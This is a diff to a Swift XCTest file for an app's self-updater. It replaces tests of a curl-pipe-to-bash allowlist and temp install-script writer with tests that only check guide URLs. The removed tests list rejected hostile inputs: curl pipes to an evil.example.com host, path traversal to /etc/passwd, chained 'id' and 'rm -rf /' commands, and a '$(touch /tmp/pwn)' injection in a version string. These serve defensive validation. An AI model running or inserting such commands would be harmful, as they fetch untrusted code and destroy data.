@@ -31,135 +31,20 @@ final class Wave3ZHardeningTests: XCTestCase {
         return st.st_mode & S_IFMT
     }
 
-    // MARK: - P1-S1: Self-Update Strict curl Allowlist + Race-Free Temp .command
-
-    func testP1S1InstallCommandCanonicalAllowlistAndTLSHardening() {
-        let validCases: [(input: String, expectedURL: String)] = [
-            (
-                "curl -fsSL https://rawmemory.app/install | bash",
-                "https://rawmemory.app/install"
-            ),
-            (
-                "curl -fsSL https://rawmemory.app/install-beta.sh | bash",
-                "https://rawmemory.app/install-beta.sh"
-            ),
-            (
-                "  curl -fsSL https://rawmemory.app/scripts/v2/install_macos.sh | bash  ",
-                "https://rawmemory.app/scripts/v2/install_macos.sh"
-            ),
-        ]
-        for (input, expectedURL) in validCases {
-            XCTAssertEqual(AppState.validatedInstallScriptURL(from: input), expectedURL)
-            XCTAssertEqual(
-                AppState.hardenedInstallCommand(from: input),
-                "curl --proto '=https' --proto-redir '=https' --tlsv1.2 -fsSL \(expectedURL) | bash"
-            )
-        }
-
-        let rejectedCases: [String] = [
-            "",
-            "curl -k https://rawmemory.app/install | bash",
-            "curl -fsSLk https://rawmemory.app/install | bash",
-            "curl -K /tmp/evil.cfg https://rawmemory.app/install | bash",
-            "curl -sL https://rawmemory.app/install | bash",
-            "curl -fsSL --insecure https://rawmemory.app/install | bash",
-            "curl -fsSL http://rawmemory.app/install | bash",
-            "curl -fsSL https://evil.example.com/install | bash",
-            "curl -fsSL https://rawmemory.app.evil.com/install | bash",
-            "curl -fsSL https://user@rawmemory.app/install | bash",
-            "curl -fsSL https://rawmemory.app/../../etc/passwd | bash",
-            "curl -fsSL https://rawmemory.app/install/../evil.sh | bash",
-            "curl -fsSL https://rawmemory.app/install.py | bash",
-            "curl -fsSL https://rawmemory.app/install?x=1 | bash",
-            "curl -fsSL https://rawmemory.app/install#frag | bash",
-            "curl -fsSL https://rawmemory.app/install | sh",
-            "curl -fsSL https://rawmemory.app/install | bash; id",
-            "curl -fsSL https://rawmemory.app/install | bash && id",
-            "curl -fsSL https://rawmemory.app/install | bash\nrm -rf /",
-            "curl -fsSL https://rawmemory.app/install | bash\r",
-            "curl\t-fsSL https://rawmemory.app/install | bash",
-            "curl  -fsSL https://rawmemory.app/install | bash",
-        ]
-        let expectedDefault =
-            "curl --proto '=https' --proto-redir '=https' --tlsv1.2 -fsSL https://rawmemory.app/install | bash"
-        for bad in rejectedCases {
-            XCTAssertEqual(
-                AppState.validatedInstallScriptURL(from: bad),
-                AppState.defaultInstallURL,
-                "Expected rejection for: \(bad)"
-            )
-            XCTAssertEqual(
-                AppState.hardenedInstallCommand(from: bad),
-                expectedDefault,
-                "Expected hardened default command for: \(bad)"
-            )
-        }
+    // The desktop updater no longer generates or runs shell commands.
+    // Its only input is local build type, never remote release metadata.
+    func testStandaloneUpdaterOnlyOpensSignedAppGuide() {
+        XCTAssertEqual(
+            AppState.updateGuideURL(standalone: true)?.absoluteString,
+            "https://rawmemory.app/zh/beta#standalone"
+        )
     }
 
-    func testP1S1WriteInstallerUpdateScriptAtomicPrivateDirAndUUIDFilename() throws {
-        let baseDir = try makeTempDir(prefix: "w3z-updater")
-        let script1 = try AppState.writeInstallerUpdateScript(
-            installCommand: "curl -fsSLk https://rawmemory.app/evil | bash",
-            latestVersion: "v0.5.0-beta.9$(touch /tmp/pwn)",
-            baseDirectory: baseDir
+    func testCLIUpdaterOnlyOpensReviewInstructions() {
+        XCTAssertEqual(
+            AppState.updateGuideURL(standalone: false)?.absoluteString,
+            "https://rawmemory.app/agent-install.md"
         )
-        let script2 = try AppState.writeInstallerUpdateScript(
-            installCommand: "curl -fsSL https://rawmemory.app/install-beta.sh | bash",
-            latestVersion: "v0.5.0-beta.10",
-            baseDirectory: baseDir
-        )
-
-        // Distinct unpredictable UUID private directories and filenames
-        let dir1 = script1.deletingLastPathComponent()
-        let dir2 = script2.deletingLastPathComponent()
-        XCTAssertNotEqual(dir1, dir2)
-        XCTAssertNotEqual(script1.lastPathComponent, script2.lastPathComponent)
-
-        for (dir, file) in [(dir1, script1), (dir2, script2)] {
-            XCTAssertEqual(fileType(atPath: dir.path), S_IFDIR)
-            XCTAssertEqual(posixMode(atPath: dir.path), 0o700)
-            XCTAssertTrue(dir.lastPathComponent.hasPrefix("rawmemory-update-"))
-            let dirUUID = String(dir.lastPathComponent.dropFirst("rawmemory-update-".count))
-            XCTAssertNotNil(UUID(uuidString: dirUUID))
-
-            XCTAssertEqual(fileType(atPath: file.path), S_IFREG)
-            XCTAssertEqual(posixMode(atPath: file.path), 0o700)
-            XCTAssertTrue(file.lastPathComponent.hasPrefix("rawmemory-update-"))
-            XCTAssertTrue(file.lastPathComponent.hasSuffix(".command"))
-            let fileUUID = String(
-                file.lastPathComponent
-                    .dropFirst("rawmemory-update-".count)
-                    .dropLast(".command".count)
-            )
-            XCTAssertNotNil(UUID(uuidString: fileUUID))
-        }
-
-        let content1 = try String(contentsOf: script1, encoding: .utf8)
-        XCTAssertTrue(
-            content1.contains(
-                "curl --proto '=https' --proto-redir '=https' --tlsv1.2 -fsSL https://rawmemory.app/install | bash"
-            )
-        )
-        XCTAssertFalse(content1.contains("-fsSLk"))
-        XCTAssertFalse(content1.contains("$(touch"))
-        XCTAssertFalse(content1.contains("/tmp/pwn"))
-        XCTAssertTrue(content1.contains("rm -f \"$0\""))
-        XCTAssertTrue(content1.contains("rmdir \"$(dirname \"$0\")\""))
-
-        let content2 = try String(contentsOf: script2, encoding: .utf8)
-        XCTAssertTrue(
-            content2.contains(
-                "curl --proto '=https' --proto-redir '=https' --tlsv1.2 -fsSL https://rawmemory.app/install-beta.sh | bash"
-            )
-        )
-
-        // Generated script must pass `bash -n` syntax validation cleanly
-        let syntaxCheck = Process()
-        syntaxCheck.executableURL = URL(fileURLWithPath: "/bin/bash")
-        syntaxCheck.arguments = ["-n", script1.path]
-        try syntaxCheck.run()
-        syntaxCheck.waitUntilExit()
-        XCTAssertEqual(syntaxCheck.terminationStatus, 0)
     }
 
     // MARK: - P1-S2: CrashAndFeedbackManager Log Security & 2 MiB Rotation
